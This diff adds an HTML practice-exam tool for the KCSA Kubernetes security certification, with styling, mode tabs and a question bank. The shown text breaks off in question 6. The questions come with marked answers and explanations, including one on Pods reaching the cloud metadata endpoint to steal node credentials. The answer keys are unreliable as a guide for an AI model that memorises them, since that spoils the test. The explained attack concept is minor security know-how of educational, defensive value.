@@ -1,0 +1,2645 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="artifact-type" content="tool">
+  <meta name="design-style" content="carbon">
+  <title>KCSA Mock Exam Simulator — 60-Question Practice Test</title>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Sans:ital,wght@0,100..700;1,100..700&family=IBM+Plex+Mono:ital,wght@0,100;0,200;0,300;0,400;0,500;0,600;0,700;1,100;1,200;1,300;1,400;1,500;1,600;1,700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      color-scheme: light;
+
+      /* Page and surfaces (Carbon) */
+      --background: #ffffff;
+      --surface-container-low: #f4f4f4;
+      --surface-container: #f4f4f4;
+      --surface-container-high: #e0e0e0;
+
+      /* Ink */
+      --on-surface: #161616;
+      --on-surface-variant: #525252;
+
+      /* Rules */
+      --outline: #8d8d8d;
+      --outline-variant: #e0e0e0;
+
+      /* Accents */
+      --primary: #0f62fe;
+      --on-primary: #ffffff;
+      --primary-hover: #0353e9;
+      --primary-container: #d0e2ff;
+      --on-primary-container: #161616;
+      --secondary: #6f6f6f;
+      --tertiary: #198038;
+      --error: #da1e28;
+      --on-error: #ffffff;
+
+      /* Data series */
+      --data-1: #0f62fe;
+      --data-2: #6929c4;
+      --data-3: #005d5d;
+      --data-4: #9f1853;
+      --data-context: #8d8d8d;
+
+      /* Fonts */
+      --font-headline: 'IBM Plex Sans', sans-serif;
+      --font-body: 'IBM Plex Sans', sans-serif;
+      --font-label: 'IBM Plex Mono', monospace;
+
+      /* Shape */
+      --rounded: 0.125rem;
+      --rounded-lg: 0.25rem;
+      --rounded-full: 0.75rem;
+
+      /* Style effects */
+      --shadow-1: 0 2px 6px rgb(0 0 0 / 0.1);
+      --shadow-2: 0 4px 12px rgb(0 0 0 / 0.12);
+      --rule: 1px solid var(--outline-variant);
+      --field-rule: 1px solid var(--outline);
+      --indicator: 2px solid var(--primary);
+
+      /* Shared semantic & focus tokens */
+      --positive: #198038;
+      --warning: #8a5000;
+      --focus: #0f62fe;
+
+      /* Type scale (Focused Tool) */
+      --display-size: clamp(1.75rem, 1.4rem + 1.2vw, 2.25rem);
+      --headline-size: clamp(1.25rem, 1.1rem + 0.5vw, 1.5rem);
+      --subhead-size: clamp(1.0625rem, 1rem + 0.25vw, 1.1875rem);
+      --body-size: clamp(0.9375rem, 0.9rem + 0.15vw, 1rem);
+      --label-size: 0.75rem;
+
+      /* Spacing scale (4pt base) */
+      --space-xs: 0.25rem;
+      --space-sm: 0.5rem;
+      --space-md: 1rem;
+      --space-lg: 1.5rem;
+      --space-xl: 2.5rem;
+      --space-2xl: 4rem;
+      --space-3xl: 6rem;
+
+      /* Motion */
+      --ease-out: cubic-bezier(0.16, 1, 0.3, 1);
+      --ease-in-out: cubic-bezier(0.65, 0, 0.35, 1);
+      --dur-micro: 120ms;
+      --dur-short: 220ms;
+      --dur-long: 420ms;
+    }
+
+    /* Base reset */
+    *, *::before, *::after { box-sizing: border-box; }
+    html, body {
+      overflow-x: clip;
+      margin: 0;
+      padding: 0;
+      background-color: var(--background);
+      color: var(--on-surface);
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      line-height: 1.5;
+      -webkit-font-smoothing: antialiased;
+    }
+    header { position: static !important; }
+
+    .page-grid {
+      display: grid;
+      gap: var(--space-lg);
+      padding: var(--space-lg);
+      max-width: 1240px;
+      margin: 0 auto;
+      overflow: hidden;
+    }
+    .page-grid * { min-width: 0; }
+
+    /* Focus rings */
+    :focus-visible {
+      outline: 2px solid var(--focus);
+      outline-offset: 2px;
+    }
+
+    /* Typography helpers */
+    .headline-display {
+      font-family: var(--font-headline);
+      font-weight: 300;
+      font-size: var(--display-size);
+      line-height: 1.15;
+      letter-spacing: 0;
+      margin: 0;
+    }
+    .headline-display strong { font-weight: 600; }
+
+    .section-heading {
+      font-family: var(--font-headline);
+      font-weight: 600;
+      font-size: var(--headline-size);
+      line-height: 1.25;
+      margin: 0;
+    }
+
+    .mono-label {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 500;
+      text-transform: uppercase;
+      letter-spacing: 0.1em;
+      color: var(--on-surface-variant);
+    }
+
+    .helper-text {
+      font-size: 0.875rem;
+      color: var(--on-surface-variant);
+      margin: 0;
+      max-width: 68ch;
+    }
+
+    /* Header & Mode Tabs */
+    .app-header {
+      display: grid;
+      gap: var(--space-md);
+      border-bottom: var(--rule);
+      padding-bottom: var(--space-md);
+    }
+    .header-top {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: var(--space-md);
+    }
+    .header-title-group {
+      display: grid;
+      gap: var(--space-xs);
+    }
+    .mode-tabs {
+      display: flex;
+      flex-wrap: wrap;
+      gap: var(--space-xs);
+      border-bottom: var(--rule);
+      margin-top: var(--space-xs);
+    }
+    .mode-tab {
+      appearance: none;
+      background: transparent;
+      border: 0;
+      border-bottom: 2px solid transparent;
+      padding: var(--space-sm) var(--space-md);
+      min-height: 44px;
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      font-weight: 400;
+      color: var(--on-surface-variant);
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: var(--space-sm);
+      transition: background-color var(--dur-micro) var(--ease-out), color var(--dur-micro) var(--ease-out);
+    }
+    .mode-tab:hover {
+      background-color: var(--surface-container);
+      color: var(--on-surface);
+    }
+    .mode-tab.is-active {
+      color: var(--on-surface);
+      font-weight: 600;
+      border-bottom: var(--indicator);
+    }
+    .mode-tab-desc {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      color: var(--on-surface-variant);
+      font-weight: 400;
+    }
+
+    /* Metric Strip */
+    .kpi-grid {
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: var(--space-md);
+    }
+    .kpi-tile {
+      background: var(--surface-container);
+      padding: var(--space-md);
+      display: grid;
+      gap: var(--space-xs);
+      align-content: start;
+    }
+    .kpi-tile.key-tile {
+      border-bottom: var(--indicator);
+    }
+    .kpi-value {
+      font-family: var(--font-label);
+      font-weight: 300;
+      font-size: 1.75rem;
+      line-height: 1.15;
+      color: var(--on-surface);
+      font-variant-numeric: tabular-nums;
+    }
+    .kpi-value.is-warning { color: var(--warning); }
+    .kpi-value.is-error { color: var(--error); }
+    .kpi-value.is-positive { color: var(--positive); }
+    .kpi-sub {
+      font-size: 0.8125rem;
+      color: var(--on-surface-variant);
+    }
+
+    /* Main Workspace Layout */
+    .workspace-grid {
+      display: grid;
+      grid-template-columns: minmax(0, 1fr) 330px;
+      gap: var(--space-lg);
+      align-items: start;
+    }
+
+    /* Question Layer */
+    .question-panel {
+      background: var(--surface-container);
+      padding: var(--space-lg);
+      display: grid;
+      gap: var(--space-lg);
+    }
+    .question-topbar {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: var(--space-sm);
+      padding-bottom: var(--space-sm);
+      border-bottom: var(--rule);
+    }
+    .question-meta-left {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: var(--space-sm);
+    }
+    .domain-tag {
+      display: inline-flex;
+      align-items: center;
+      height: 24px;
+      padding: 0 var(--space-sm);
+      background: var(--primary-container);
+      color: var(--on-primary-container);
+      border-radius: var(--rounded-full);
+      font-size: var(--label-size);
+      font-weight: 400;
+    }
+    .status-tag {
+      display: inline-flex;
+      align-items: center;
+      height: 24px;
+      padding: 0 var(--space-sm);
+      background: var(--surface-container-high);
+      color: var(--on-surface);
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+    }
+    .status-tag.is-correct {
+      background: var(--background);
+      color: var(--positive);
+      border-left: 3px solid var(--positive);
+    }
+    .status-tag.is-incorrect {
+      background: var(--background);
+      color: var(--error);
+      border-left: 3px solid var(--error);
+    }
+
+    .question-stem {
+      font-size: var(--subhead-size);
+      font-weight: 500;
+      line-height: 1.5;
+      color: var(--on-surface);
+      margin: 0;
+      max-width: 68ch;
+    }
+    .question-stem code,
+    .explanation-body code,
+    .option-text code {
+      font-family: var(--font-label);
+      font-size: 0.875em;
+      background: var(--surface-container-high);
+      color: var(--on-surface);
+      padding: 0.1em 0.35em;
+    }
+
+    .code-snippet {
+      background: var(--background);
+      border: var(--rule);
+      border-left: 3px solid var(--outline);
+      padding: var(--space-md);
+      font-family: var(--font-label);
+      font-size: 0.84rem;
+      line-height: 1.55;
+      color: var(--on-surface);
+      overflow-x: auto;
+      white-space: pre;
+      margin: 0;
+    }
+
+    /* Option Buttons */
+    .options-list {
+      display: grid;
+      gap: var(--space-sm);
+    }
+    .option-btn {
+      appearance: none;
+      width: 100%;
+      min-height: 48px;
+      background: var(--background);
+      border: var(--rule);
+      border-left: 3px solid transparent;
+      padding: var(--space-md);
+      text-align: left;
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      color: var(--on-surface);
+      cursor: pointer;
+      display: grid;
+      grid-template-columns: 28px minmax(0, 1fr) auto;
+      align-items: start;
+      gap: var(--space-md);
+      transition: background-color var(--dur-micro) var(--ease-out), box-shadow var(--dur-micro) var(--ease-out);
+    }
+    .option-btn:hover:not(:disabled) {
+      background: var(--surface-container-high);
+    }
+    .option-btn:disabled {
+      cursor: default;
+    }
+    .option-letter {
+      font-family: var(--font-label);
+      font-size: 0.875rem;
+      font-weight: 600;
+      color: var(--on-surface-variant);
+      padding-top: 1px;
+    }
+    .option-text {
+      line-height: 1.45;
+      max-width: 65ch;
+    }
+    .option-badge {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 500;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      padding-top: 2px;
+      white-space: nowrap;
+    }
+
+    .option-btn.is-selected {
+      background: var(--primary-container);
+      color: var(--on-primary-container);
+      border-left: 3px solid var(--primary);
+    }
+    .option-btn.is-selected .option-letter {
+      color: var(--on-primary-container);
+    }
+    .option-btn.is-correct {
+      background: var(--background);
+      border-left: 3px solid var(--positive);
+      box-shadow: inset 0 0 0 1px var(--positive);
+    }
+    .option-btn.is-correct .option-letter,
+    .option-btn.is-correct .option-badge {
+      color: var(--positive);
+    }
+    .option-btn.is-incorrect {
+      background: var(--background);
+      border-left: 3px solid var(--error);
+      box-shadow: inset 0 0 0 1px var(--error);
+    }
+    .option-btn.is-incorrect .option-letter,
+    .option-btn.is-incorrect .option-badge {
+      color: var(--error);
+    }
+
+    /* Explanation Strip (Carbon Notification Pattern) */
+    .explanation-box {
+      background: var(--background);
+      border: var(--rule);
+      border-left: 3px solid var(--primary);
+      padding: var(--space-md);
+      display: grid;
+      gap: var(--space-sm);
+    }
+    .explanation-box.is-correct { border-left-color: var(--positive); }
+    .explanation-box.is-incorrect { border-left-color: var(--error); }
+    .explanation-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: var(--space-sm);
+    }
+    .explanation-title {
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+    }
+    .explanation-title.is-correct { color: var(--positive); }
+    .explanation-title.is-incorrect { color: var(--error); }
+    .explanation-body {
+      margin: 0;
+      font-size: 0.9375rem;
+      line-height: 1.55;
+      color: var(--on-surface);
+      max-width: 65ch;
+    }
+
+    /* Controls & Buttons (Carbon) */
+    .btn {
+      appearance: none;
+      border: 1px solid transparent;
+      border-radius: 0;
+      min-height: 44px;
+      padding: var(--space-sm) var(--space-lg);
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      font-weight: 400;
+      text-align: left;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: var(--space-md);
+      transition: background-color var(--dur-micro) var(--ease-out), color var(--dur-micro) var(--ease-out);
+    }
+    .btn-primary {
+      background: var(--primary);
+      color: var(--on-primary);
+      padding-right: var(--space-xl);
+    }
+    .btn-primary:hover:not(:disabled) {
+      background: var(--primary-hover);
+    }
+    .btn-secondary {
+      background: transparent;
+      color: var(--primary);
+      border-color: var(--primary);
+    }
+    .btn-secondary:hover:not(:disabled) {
+      background: var(--primary-container);
+      color: var(--on-primary-container);
+    }
+    .btn-ghost {
+      background: transparent;
+      color: var(--primary);
+      padding: var(--space-sm) var(--space-md);
+    }
+    .btn-ghost:hover:not(:disabled) {
+      background: var(--surface-container-high);
+      color: var(--on-surface);
+    }
+    .btn-danger {
+      background: transparent;
+      color: var(--error);
+      border-color: var(--error);
+    }
+    .btn-danger:hover:not(:disabled) {
+      background: var(--error);
+      color: var(--on-error);
+    }
+    .btn:disabled {
+      opacity: 0.45;
+      cursor: not-allowed;
+    }
+
+    .flag-btn {
+      appearance: none;
+      min-height: 44px;
+      padding: 0 var(--space-md);
+      background: var(--background);
+      border: var(--rule);
+      color: var(--on-surface-variant);
+      font-family: var(--font-label);
+      font-size: var(--label-size);
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: var(--space-xs);
+    }
+    .flag-btn:hover { background: var(--surface-container-high); color: var(--on-surface); }
+    .flag-btn.is-flagged {
+      border-color: var(--warning);
+      color: var(--warning);
+      font-weight: 600;
+    }
+
+    .question-footer {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: end;
+      gap: var(--space-md);
+      padding-top: var(--space-md);
+      border-top: var(--rule);
+    }
+    .nav-actions {
+      display: flex;
+      flex-wrap: wrap;
+      gap: var(--space-sm);
+      align-items: center;
+    }
+
+    /* Inputs & Selects */
+    .field-group {
+      display: grid;
+      gap: var(--space-xs);
+    }
+    .field-label {
+      font-size: var(--label-size);
+      font-weight: 500;
+      color: var(--on-surface-variant);
+    }
+    .carbon-select {
+      appearance: none;
+      height: 44px;
+      background-color: var(--background);
+      border: 0;
+      border-bottom: var(--field-rule);
+      padding: 0 var(--space-xl) 0 var(--space-md);
+      font-family: var(--font-body);
+      font-size: var(--body-size);
+      color: var(--on-surface);
+      cursor: pointer;
+      background-image: linear-gradient(45deg, transparent 50%, var(--on-surface) 50%), linear-gradient(135deg, var(--on-surface) 50%, transparent 50%);
+      background-position: calc(100% - 18px) 19px, calc(100% - 13px) 19px;
+      background-size: 5px 5px, 5px 5px;
+      background-repeat: no-repeat;
+    }
+
+    /* Sidebar Navigator */
+    .sidebar-stack {
+      display: grid;
+      gap: var(--space-md);
+    }
+    .side-panel {
+      background: var(--surface-container);
+      padding: var(--space-md);
+      display: grid;
+      gap: var(--space-md);
+    }
+    .side-panel-head {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: var(--space-sm);
+      padding-bottom: var(--space-sm);
+      border-bottom: var(--rule);
+    }
+    .side-panel-title {
+      font-size: 0.9375rem;
+      font-weight: 600;
+      margin: 0;
+    }
+
+    .matrix-grid {
+      display: grid;
+      grid-template-columns: repeat(6, minmax(0, 1fr));
+      gap: 4px;
+    }
+    .matrix-cell {
+      appearance: none;
+      position: relative;
+      height: 44px;
+      background: var(--background);
+      border: var(--rule);
+      font-family: var(--font-label);
+      font-size: 0.8125rem;
+      color: var(--on-surface);
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      transition: background-color var(--dur-micro) var(--ease-out);
+    }
+    .matrix-cell:hover { background: var(--surface-container-high); }
+    .matrix-cell.is-current {
+      outline: 2px solid var(--primary);
+      outline-offset: -2px;
+      font-weight: 700;
+    }
+    .matrix-cell.is-answered {
+      background: var(--primary-container);
+      color: var(--on-primary-container);
+    }
+    .matrix-cell.is-correct {
+      background: var(--background);
+      border-bottom: 3px solid var(--positive);
+      color: var(--positive);
+      font-weight: 600;
+    }
+    .matrix-cell.is-incorrect {
+      background: var(--background);
+      border-bottom: 3px solid var(--error);
+      color: var(--error);
+      font-weight: 600;
+    }
+    .matrix-cell.is-flagged::after {
+      content: "";
+      position: absolute;
+      top: 3px;
+      right: 3px;
+      width: 6px;
+      height: 6px;
+      background: var(--warning);
+    }
+
+    .legend-row {
+      display: flex;
+      flex-wrap: wrap;
+      gap: var(--space-sm) var(--space-md);
+      font-size: var(--label-size);
+      color: var(--on-surface-variant);
+    }
+    .legend-item {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+    }
+    .legend-swatch {
+      width: 10px;
+      height: 10px;
+      display: inline-block;
+      border: var(--rule);
+      background: var(--background);
+    }
+    .legend-swatch.is-answered { background: var(--primary-container); border-color: var(--primary); }
+    .legend-swatch.is-correct { border-bottom: 3px solid var(--positive); }
+    .legend-swatch.is-incorrect { border-bottom: 3px solid var(--error); }
+    .legend-swatch.is-flagged { background: var(--warning); border-color: var(--warning); }
+
+    /* Domain Breakdown Table */
+    .domain-table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 0.8125rem;
+    }
+    .domain-table th {
+      background: var(--surface-container-high);
+      font-family: var(--font-label);
+      font-size: 0.6875rem;
+      font-weight: 500;
+      text-transform: uppercase;
+      letter-spacing: 0.08em;
+      color: var(--on-surface-variant);
+      text-align: left;
+      padding: var(--space-xs) var(--space-sm);
+    }
+    .domain-table th.num,
+    .domain-table td.num {
+      text-align: right;
+      font-family: var(--font-label);
+      font-variant-numeric: tabular-nums;
+    }
+    .domain-table td {
+      padding: var(--space-xs) var(--space-sm);
+      border-top: var(--rule);
+      vertical-align: top;
+    }
+    .domain-table tr:nth-child(even) td {
+      background: var(--background);
+    }
+
+    /* Exam Briefing & Results Views */
+    .briefing-panel,
+    .results-panel {
+      background: var(--surface-container);
+      padding: var(--space-lg);
+      display: grid;
+      gap: var(--space-lg);
+    }
+    .briefing-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(min(220px, 100%), 1fr));
+      gap: var(--space-md);
+    }
+    .briefing-tile {
+      background: var(--background);
+      padding: var(--space-md);
+      border-top: var(--rule);
+      display: grid;
+      gap: var(--space-xs);
+    }
+
+    .verdict-banner {
+      background: var(--background);
+      padding: var(--space-lg);
+      border-left: 4px solid var(--primary);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: var(--space-lg);
+    }
+    .verdict-banner.is-pass { border-left-color: var(--positive); }
+    .verdict-banner.is-review { border-left-color: var(--error); }
+
+    /* Bar Chart (Carbon flat-topped square bars) */
+    .domain-chart {
+      display: grid;
+      gap: var(--space-sm);
+      background: var(--background);
+      padding: var(--space-md);
+      border: var(--rule);
+    }
+    .chart-row {
+      display: grid;
+      grid-template-columns: minmax(160px, 1.3fr) minmax(0, 2fr) 72px;
+      align-items: center;
+      gap: var(--space-md);
+    }
+    .chart-bar-track {
+      height: 14px;
+      background: var(--surface-container);
+      position: relative;
+      overflow: hidden;
+    }
+    .chart-bar-fill {
+      height: 100%;
+      background: var(--data-1);
+      border-radius: 0;
+      transition: width var(--dur-short) var(--ease-out);
+    }
+    .chart-bar-fill.is-pass { background: var(--positive); }
+    .chart-bar-fill.is-low { background: var(--error); }
+
+    .review-list {
+      display: grid;
+      gap: var(--space-md);
+    }
+    .review-card {
+      background: var(--background);
+      border: var(--rule);
+      border-left: 3px solid var(--outline);
+      padding: var(--space-md);
+      display: grid;
+      gap: var(--space-sm);
+    }
+    .review-card.is-correct { border-left-color: var(--positive); }
+    .review-card.is-incorrect { border-left-color: var(--error); }
+
+    .inline-msg {
+      background: var(--background);
+      border-left: 3px solid var(--primary);
+      padding: var(--space-sm) var(--space-md);
+      font-size: 0.875rem;
+      color: var(--on-surface);
+    }
+    .inline-msg.is-warning { border-left-color: var(--warning); }
+
+    .source-note {
+      border-top: var(--rule);
+      padding-top: var(--space-md);
+      font-size: 0.8125rem;
+      color: var(--on-surface-variant);
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      gap: var(--space-sm);
+    }
+
+    @media (max-width: 960px) {
+      .workspace-grid {
+        grid-template-columns: 1fr;
+      }
+      .kpi-grid {
+        grid-template-columns: repeat(2, minmax(0, 1fr));
+      }
+    }
+
+    @media (max-width: 640px) {
+      .page-grid {
+        padding: var(--space-md);
+        gap: var(--space-md);
+      }
+      .kpi-grid {
+        grid-template-columns: 1fr;
+      }
+      .chart-row {
+        grid-template-columns: 1fr;
+        gap: var(--space-xs);
+      }
+      .question-panel,
+      .briefing-panel,
+      .results-panel {
+        padding: var(--space-md);
+      }
+      .matrix-grid {
+        grid-template-columns: repeat(6, minmax(0, 1fr));
+      }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after {
+        animation-duration: 0.01ms !important;
+        transition-duration: 0.01ms !important;
+        scroll-behavior: auto !important;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="page-grid">
+    <header class="app-header">
+      <div class="header-top">
+        <div class="header-title-group">
+          <span class="mono-label">Linux Foundation KCSA Practice Assessment (60 Items)</span>
+          <h1 class="headline-display">KCSA Certification <strong>Mock Exam</strong></h1>
+          <p class="helper-text">
+            Aligned to the official Kubernetes and Cloud Native Security Associate (KCSA) blueprint across all six domains. Choose Study Mode for immediate explanations after every question, or Exam Mode for a 90-minute proctored-style test with full results after submission.
+          </p>
+        </div>
+      </div>
+
+      <nav class="mode-tabs" aria-label="Test Mode Selector">
+        <button type="button" id="tab-study" class="mode-tab is-active" onclick="switchMode('study')">
+          <span>Study Mode</span>
+          <span class="mode-tab-desc">Answers after each question</span>
+        </button>
+        <button type="button" id="tab-exam" class="mode-tab" onclick="switchMode('exam')">
+          <span>Exam Mode</span>
+          <span class="mode-tab-desc">90:00 · Results after full exam</span>
+        </button>
+      </nav>
+    </header>
+
+    <section class="kpi-grid" aria-label="Session Status Metrics">
+      <div class="kpi-tile key-tile">
+        <span class="mono-label" id="kpi-1-label">Session Mode</span>
+        <span class="kpi-value" id="kpi-1-value">STUDY</span>
+        <span class="kpi-sub" id="kpi-1-sub">Immediate answer reveal</span>
+      </div>
+      <div class="kpi-tile">
+        <span class="mono-label" id="kpi-2-label">Progress</span>
+        <span class="kpi-value" id="kpi-2-value">0 / 60</span>
+        <span class="kpi-sub" id="kpi-2-sub">Questions answered</span>
+      </div>
+      <div class="kpi-tile">
+        <span class="mono-label" id="kpi-3-label">Current Domain</span>
+        <span class="kpi-value" id="kpi-3-value">14%</span>
+        <span class="kpi-sub" id="kpi-3-sub">Overview of Cloud Native Security</span>
+      </div>
+      <div class="kpi-tile">
+        <span class="mono-label" id="kpi-4-label">Score</span>
+        <span class="kpi-value" id="kpi-4-value">—</span>
+        <span class="kpi-sub" id="kpi-4-sub">Live study accuracy</span>
+      </div>
+    </section>
+
+    <main class="workspace-grid">
+      <section id="main-stage" aria-live="polite"></section>
+
+      <aside class="sidebar-stack" aria-label="Question Navigator and Domain Blueprint">
+        <div class="side-panel">
+          <div class="side-panel-head">
+            <h2 class="side-panel-title">Question Matrix (1–60)</h2>
+            <span class="mono-label" id="flagged-counter">0 Flagged</span>
+          </div>
+          <div class="matrix-grid" id="matrix-grid"></div>
+          <div class="legend-row" id="matrix-legend"></div>
+        </div>
+
+        <div class="side-panel">
+          <div class="side-panel-head">
+            <h2 class="side-panel-title">Official KCSA Blueprint</h2>
+            <span class="mono-label">60 Qs</span>
+          </div>
+          <table class="domain-table" id="blueprint-table">
+            <thead>
+              <tr>
+                <th>Domain</th>
+                <th class="num">Wt</th>
+                <th class="num">Qs</th>
+                <th class="num" id="bp-score-col">Done</th>
+              </tr>
+            </thead>
+            <tbody id="blueprint-tbody"></tbody>
+          </table>
+        </div>
+
+        <div class="side-panel">
+          <div class="side-panel-head">
+            <h2 class="side-panel-title">Session Controls</h2>
+          </div>
+          <div class="field-group" id="study-filter-wrap">
+            <label for="domain-filter" class="field-label">Filter Questions by Domain (Study Mode)</label>
+            <select id="domain-filter" class="carbon-select" onchange="setDomainFilter(this.value)">
+              <option value="all">All 6 Domains (60 questions)</option>
+              <option value="1">1. Overview of Cloud Native Security (8)</option>
+              <option value="2">2. Kubernetes Cluster Component Security (13)</option>
+              <option value="3">3. Kubernetes Security Fundamentals (13)</option>
+              <option value="4">4. Kubernetes Threat Model (10)</option>
+              <option value="5">5. Platform Security (10)</option>
+              <option value="6">6. Compliance and Security Frameworks (6)</option>
+            </select>
+          </div>
+          <div class="nav-actions">
+            <button type="button" class="btn btn-secondary" onclick="exportReport()">Export Summary (.txt)</button>
+            <button type="button" id="reset-btn" class="btn btn-danger" onclick="handleResetClick(this)">Reset Current Mode</button>
+          </div>
+          <div id="control-feedback" class="inline-msg" style="display:none;"></div>
+        </div>
+      </aside>
+    </main>
+
+    <footer class="source-note">
+      <span>Curriculum grounded in Linux Foundation KCSA exam objectives (2025–2026) and KodeKloud KCSA study notes.</span>
+      <span>Practice benchmark target: 75% (45 / 60 correct).</span>
+    </footer>
+  </div>
+
+  <api-shim></api-shim>
+
+  <script>
+    const DOMAINS = [
+      { id: 1, name: `Overview of Cloud Native Security`, short: `Cloud Native`, weight: 14, count: 8 },
+      { id: 2, name: `Kubernetes Cluster Component Security`, short: `Cluster Components`, weight: 22, count: 13 },
+      { id: 3, name: `Kubernetes Security Fundamentals`, short: `K8s Fundamentals`, weight: 22, count: 13 },
+      { id: 4, name: `Kubernetes Threat Model`, short: `Threat Model`, weight: 16, count: 10 },
+      { id: 5, name: `Platform Security`, short: `Platform Security`, weight: 16, count: 10 },
+      { id: 6, name: `Compliance and Security Frameworks`, short: `Compliance`, weight: 10, count: 6 }
+    ];
+
+    const QUESTIONS = [
+      // DOMAIN 1: Overview of Cloud Native Security (14% -> 8 questions)
+      {
+        id: 1,
+        domain: 1,
+        stem: `According to the 4Cs of Cloud Native Security model, why is hardening the Code layer alone insufficient to protect a Kubernetes workload?`,
+        code: ``,
+        options: [
+          `Each inner layer depends on the security of the outer layers; an insecure Cloud or Cluster layer undermines hardened application code`,
+          `The Code layer only enforces NetworkPolicies and cannot validate TLS certificates inside a container`,
+          `Container runtimes automatically bypass application authentication checks when running on managed cloud nodes`,
+          `Kubernetes Pod Security Admission disables application-level input validation by default`
+        ],
+        answer: 0,
+        explanation: `The 4Cs model (Cloud, Cluster, Container, Code) is concentric: every inner layer inherits risk from the layers outside it. If the Cloud firewall or Cluster API server is exposed, hardened application code cannot prevent host or cluster takeover.`
+      },
+      {
+        id: 2,
+        domain: 1,
+        stem: `In a managed Kubernetes service (such as EKS, GKE, or AKS), how does the Shared Responsibility Model divide security duties?`,
+        code: ``,
+        options: [
+          `The cloud provider secures both the control plane and all customer RBAC, Secrets, and Pod Security configurations`,
+          `The customer retains full responsibility for patching the managed control plane etcd nodes and underlying hypervisors`,
+          `The provider secures the managed control plane and physical cloud infrastructure, while the customer secures RBAC, network policies, container images, and workloads`,
+          `Responsibility only shifts to the customer if the cluster runs non-Linux worker nodes`
+        ],
+        answer: 2,
+        explanation: `Under the Shared Responsibility Model, managed Kubernetes shifts control-plane operations and physical infrastructure ("security of the cloud") to the provider, while the customer remains responsible for "security in the cloud" including RBAC, NetworkPolicies, Secrets, and container images.`
+      },
+      {
+        id: 3,
+        domain: 1,
+        stem: `A compromised Pod with unrestricted egress and hostNetwork access queries http://169.254.169.254 from inside a cloud-hosted cluster. What is the primary security risk?`,
+        code: ``,
+        options: [
+          `Exposing the CoreDNS cluster-local zone file to external resolvers`,
+          `Stealing temporary IAM credentials or instance metadata assigned to the worker node`,
+          `Forcing kube-proxy to flush all ClusterIP iptables NAT rules`,
+          `Triggering an immediate kubelet certificate rotation failure`
+        ],
+        answer: 1,
+        explanation: `169.254.169.254 is the cloud provider instance metadata endpoint. If a Pod can reach it and the node has an overly permissive IAM role, an attacker can exfiltrate cloud credentials to escalate privileges in the cloud account.`
+      },
+      {
+        id: 4,
+        domain: 1,
+        stem: `Which cloud-native threat management pairing correctly matches the major cloud provider with its managed SIEM/threat-detection service?`,
+        code: ``,
+        options: [
+          `AWS WAF for ML-driven account threat detection; Azure Sentinel for container image signing`,
+          `Amazon GuardDuty (AWS), Azure Sentinel (Azure), and Security Command Center (GCP)`,
+          `Google Cloud Armor for etcd encryption; Amazon Bottlerocket for DDoS mitigation`,
+          `Azure Policy for DNS resolution; GCP Binary Authorization for WAF SQL injection filtering`
+        ],
+        answer: 1,
+        explanation: `Amazon GuardDuty (AWS), Azure Sentinel (Microsoft Azure), and Security Command Center (GCP) provide continuous threat detection and SIEM/SOAR capabilities. AWS WAF, Azure WAF, and Google Cloud Armor are Web Application Firewalls.`
+      },
+      {
+        id: 5,
+        domain: 1,
+        stem: `Which statement accurately describes Kubernetes' default security posture out of the box?`,
+        code: ``,
+        options: [
+          `Kubernetes is not "secure by default"; protections like NetworkPolicies, PSA enforcement, encryption at rest, and audit logging require explicit configuration`,
+          `Kubernetes blocks all cross-namespace Pod traffic by default until a NetworkPolicy allows it`,
+          `Kubernetes encrypts all Secret objects in etcd using AES-CBC automatically during cluster initialization`,
+          `Kubernetes enables Pod Security Admission in enforce=restricted mode across all namespaces at install time`
+        ],
+        answer: 0,
+        explanation: `Kubernetes prioritizes usability and flat connectivity by default. Most critical controls—including NetworkPolicy restrictions, Pod Security Admission enforcement, etcd encryption at rest, and API audit logging—must be explicitly enabled and configured.`
+      },
+      {
+        id: 6,
+        domain: 1,
+        stem: `A development team deploys production containers using the <code>:latest</code> image tag from a public registry without digest pinning or scanning. What primary supply-chain risk does this introduce?`,
+        code: ``,
+        options: [
+          `The kube-scheduler refuses to place Pods tagged :latest onto tainted control-plane nodes`,
+          `The :latest tag is mutable and may point to unpatched CVEs or unverified upstream changes without an audit trail`,
+          `Containerd automatically forces :latest containers to run with readOnlyRootFilesystem: true`,
+          `Docker Hub blocks image pulls unless the :latest tag is signed with Cosign`
+        ],
+        answer: 1,
